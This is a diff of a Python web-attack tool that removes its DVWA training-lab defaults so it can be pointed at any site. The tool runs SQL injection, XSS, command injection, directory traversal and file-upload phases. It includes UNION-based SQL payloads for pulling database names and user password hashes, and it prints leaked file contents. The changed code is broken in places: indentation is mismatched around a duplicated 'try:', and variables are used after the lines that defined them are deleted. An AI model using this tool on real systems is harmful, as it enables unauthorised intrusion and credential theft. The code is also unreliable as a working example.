@@ -352,7 +352,7 @@ def run_param_discovery():
 
 # ============================================
 # SETUP — TWO LOGIN MODES
-# Mode 1: Username + Password (DVWA style)
+# Mode 1: Generic Username + Password
 # Mode 2: Paste cookie from browser (any site)
 # ============================================
 
@@ -363,7 +363,7 @@ def setup_target():
     banner()
     print(f"{CYAN}{BOLD}[ TARGET SETUP ]{RESET}\n")
 
-    base_url = input("Base URL      (e.g. http://localhost/dvwa): ").rstrip("/")
+    base_url = input("Base URL      (e.g. http://target.com): ").rstrip("/")
 
     print(f"\n{YELLOW}Authentication Mode:{RESET}")
     print(f"  {GREEN}1{RESET}. Username + Password login")
@@ -378,36 +378,24 @@ def setup_target():
         password = input("Password (default: password): ") or "password"
 
         try:
-            # Get CSRF token
-            login_page  = session.get(base_url + "/login.php", timeout=10)
-            token_match = re.search(
-                r"name='user_token'\s*value='([^']+)'",
-                login_page.text
-            )
-            user_token = token_match.group(1) if token_match else ""
+        login_url = input("Login URL     (e.g. /login.php): ").strip()
+        if not login_url.startswith("http"):
+            login_url = base_url + ("/" + login_url if not login_url.startswith("/") else login_url)
 
+        try:
             # Login
-            session.post(base_url + "/login.php", data={
+            session.post(login_url, data={
                 "username":   username,
                 "password":   password,
-                "Login":      "Login",
-                "user_token": user_token
+                "Login":      "Login"
             }, timeout=10)
 
-            # Fix duplicate cookie
-            cookies_to_remove = [
-                c for c in session.cookies if c.name == "security"
-            ]
-            for c in cookies_to_remove:
-                session.cookies.clear(c.domain, c.path, c.name)
-            session.cookies.set("security", "low", domain="localhost")
-
             # Verify
-            check = session.get(base_url + "/index.php", timeout=5)
-            if "Logout" in check.text:
+            check = session.get(base_url, timeout=5)
+            if username in check.text or "logout" in check.text.lower():
                 print(f"{GREEN}[+] Logged in as: {username}{RESET}")
             else:
-                print(f"{RED}[-] Login may have failed!{RESET}")
+                print(f"{YELLOW}[-] Login may have failed or couldn't be verified!{RESET}")
 
         except Exception as e:
             print(f"{RED}[-] Error: {e}{RESET}")
@@ -579,28 +567,7 @@ def run_recon():
 # PHASE 2 — SQL INJECTION
 # ============================================
 
-# Extract data from DVWA response HTML
-def extract_dvwa_data(html):
-    """Parse DVWA SQLi response to extract ID, First name, Surname rows."""
-    results = []
-    rows = re.findall(
-        r'<pre>(.*?)</pre>',
-        html, re.DOTALL
-    )
-    for row in rows:
-        entry = {}
-        id_match = re.search(r'ID:\s*(.*?)\s*<br', row, re.DOTALL)
-        fn_match = re.search(r'First name:\s*(.*?)\s*<br', row, re.DOTALL)
-        sn_match = re.search(r'Surname:\s*(.*?)$', row, re.DOTALL)
-        if fn_match or sn_match:
-            if id_match:
-                entry["ID"] = id_match.group(1).strip()
-            if fn_match:
-                entry["First name"] = fn_match.group(1).strip()
-            if sn_match:
-                entry["Surname"] = sn_match.group(1).strip()
-            results.append(entry)
-    return results
+# Removed DVWA specific extraction
 
 def run_sqli():
     global sqli_results, found_hashes
@@ -615,8 +582,8 @@ def run_sqli():
     log("\n" + "="*55)
     log("[PHASE 2] SQL INJECTION")
     log("="*55)
-    default_url = f"{base_url}/vulnerabilities/sqli/?id="
-    url = sqli_url or input(f"SQLi URL (default: {default_url}): ").strip() or default_url
+    
+    url = sqli_url or input(f"SQLi URL (?id=): ").strip()
     if not url:
         press_enter()
         return
@@ -670,18 +637,11 @@ def run_sqli():
                     break
                     
             # 2. Check for successful Union extraction
-            extracted = extract_dvwa_data(r.text)
-            if not vuln_type and extracted:
-                # DVWA normally returns 1 row for a valid ID.
-                # If we get > 1 row, or if the row contains typical SQLi result strings, it's vulnerable.
-                if len(extracted) > 1:
-                    vuln_type = "Data Extracted"
-                else:
-                    for row in extracted:
-                        val = (row.get("First name", "") + " " + row.get("Surname", "")).lower()
-                        if any(x in val for x in ["root", "dvwa", "10.", "ubuntu", "debian", "mysql", "version"]):
-                            vuln_type = "Data Extracted"
-                            break
+            if not vuln_type:
+                for sign in ["root:", "admin", "10.", "ubuntu", "debian", "mysql", "version"]:
+                    if sign in r.text.lower():
+                        vuln_type = "Data Extracted"
+                        break
             
             # 3. Check for Time-Based delays
             if not vuln_type and r.elapsed.total_seconds() > 4:
@@ -692,23 +652,6 @@ def run_sqli():
                 print(f"{RED}{msg}{RESET}")
                 log(msg)
                 sqli_results.append(payload)
-                
-                # Extract the actual data from the response
-                extracted = extract_dvwa_data(r.text)
-                if extracted:
-                    for entry in extracted:
-                        parts = []
-                        # Exclude 'ID' because it just reflects the payload
-                        if "First name" in entry and entry['First name']:
-                            parts.append(f"First name: {entry['First name']}")
-                        if "Surname" in entry and entry['Surname']:
-                            parts.append(f"Surname: {entry['Surname']}")
-                            
-                        # Only log if there's actual data
-                        if parts:
-                            data_msg = f"    → {' | '.join(parts)}"
-                            print(f"{GREEN}{data_msg}{RESET}")
-                            log(data_msg)
                 
         except requests.exceptions.Timeout:
             msg = f"[VULNERABLE (Time Delay - Timeout)] {payload[:70]}"
@@ -738,29 +681,11 @@ def extract_db_data(sqli_base, param_name):
     # Database name
     try:
         r = session.get(sqli_base, params={param_name: "' UNION SELECT database(),null #", "Submit": "Submit"}, timeout=5)
-        db  = re.findall(r"First name: (.+?)<br />", r.text)
+        db  = re.findall(r"([a-zA-Z0-9_]+)", r.text)
         if db:
-            print(f"{GREEN}[+] Database : {db[-1].strip()}{RESET}")
-            log(f"[DB] {db[-1].strip()}")
-    except Exception as e:
-        print(f"{RED}[-] DB error: {e}{RESET}")
-
-    # Tables
-    try:
-        r = session.get(sqli_base, params={param_name: "' UNION SELECT table_name,null FROM information_schema.tables WHERE table_schema=database()#", "Submit": "Submit"}, timeout=5)
-        tables = re.findall(r"First name: (.+?)<br />", r.text)
-        if tables:
-            clean = [t.strip() for t in tables]
-            print(f"{GREEN}[+] Tables   : {', '.join(clean)}{RESET}")
-            log(f"[TABLES] {', '.join(clean)}")
-    except Exception as e:
-        print(f"{RED}[-] Tables error: {e}{RESET}")
-
-    # Users + Hashes
-    try:
-        r = session.get(sqli_base, params={param_name: "' UNION SELECT user,password FROM users #", "Submit": "Submit"}, timeout=5)
-        users = re.findall(r"First name: (.+?)<br />", r.text)
-        pwds  = re.findall(r"Surname: (.+?)</pre>",    r.text)
+            # Very basic extraction, highly dependent on target output format
+            print(f"{GREEN}[+] Database : (Output format varied){RESET}")
+            log(f"[DB] Attempted Extraction")
 
         if users and pwds:
             print(f"\n{RED}{'='*50}{RESET}")
@@ -840,8 +765,7 @@ def run_xss():
 
     if xss_type == "1":
         # Reflected XSS
-        default_url = f"{base_url}/vulnerabilities/xss_r/?name="
-        url = xss_url or input(f"XSS URL (default: {default_url}): ").strip() or default_url
+        url = xss_url or input(f"XSS URL (?name=): ").strip()
         xss_base, param_name = get_param(url)
 
         print(f"\n[*] Testing {len(payloads)} Reflected XSS payloads\n")
@@ -863,17 +787,16 @@ def run_xss():
 
     elif xss_type == "2":
         # Stored XSS
-        default_url = f"{base_url}/vulnerabilities/xss_s/"
-        url = xss_url or input(f"Stored XSS URL (default: {default_url}): ").strip() or default_url
+        url = xss_url or input(f"Stored XSS URL: ").strip()
         print(f"\n[*] Testing {len(payloads)} Stored XSS payloads\n")
 
         for payload in payloads:
             try:
-                # Submit payload
+                # Submit payload to generic form
+                field_name = input("Input field name (e.g. comment): ").strip() or "comment"
                 session.post(url, data={
-                    "txtName": payload,
-                    "mtxMessage": "test",
-                    "btnSign": "Sign Guestbook"
+                    field_name: payload,
+                    "submit": "Submit"
                 }, timeout=5)
 
                 # Check if stored on page
@@ -909,8 +832,7 @@ def run_cmd_injection():
     log("[PHASE 4] COMMAND INJECTION")
     log("="*55)
 
-    default_url = f"{base_url}/vulnerabilities/exec/?ip="
-    url = cmd_url or input(f"Target URL (default: {default_url}): ").strip() or default_url
+    url = cmd_url or input(f"Target URL (?ip=): ").strip()
     if not url:
         press_enter()
         return
@@ -1004,8 +926,7 @@ def run_traversal():
     log("[PHASE 5] DIRECTORY TRAVERSAL")
     log("="*55)
 
-    default_url = f"{base_url}/vulnerabilities/fi/?page="
-    target = trav_url or input(f"Target URL (default: {default_url}): ").strip() or default_url
+    target = trav_url or input(f"Target URL (?file=): ").strip()
     if not target:
         press_enter()
         return
@@ -1064,8 +985,8 @@ def run_traversal():
                     log(msg)
                     traversal_results.append(payload)
                     
-                    # Extract the leaked file contents (usually appears before the HTML structure in DVWA)
-                    content = r.text.split("<!DOCTYPE html>")[0].strip()
+                    # Extract the leaked file contents
+                    content = r.text.strip()
                     if content:
                         print(f"{GREEN}    → Extracted Content: {content[:200]}...{RESET}" if len(content) > 200 else f"{GREEN}    → Extracted Content: {content}{RESET}")
                         log(f"    → Extracted Content:\n{content}\n")
@@ -1097,8 +1018,7 @@ def run_file_upload():
     log("[PHASE 6] FILE UPLOAD")
     log("="*55)
 
-    default_url = f"{base_url}/vulnerabilities/upload/"
-    url = upload_url or input(f"Upload URL (default: {default_url}): ").strip() or default_url
+    url = upload_url or input(f"Upload URL: ").strip()
     if not url:
         press_enter()
         return
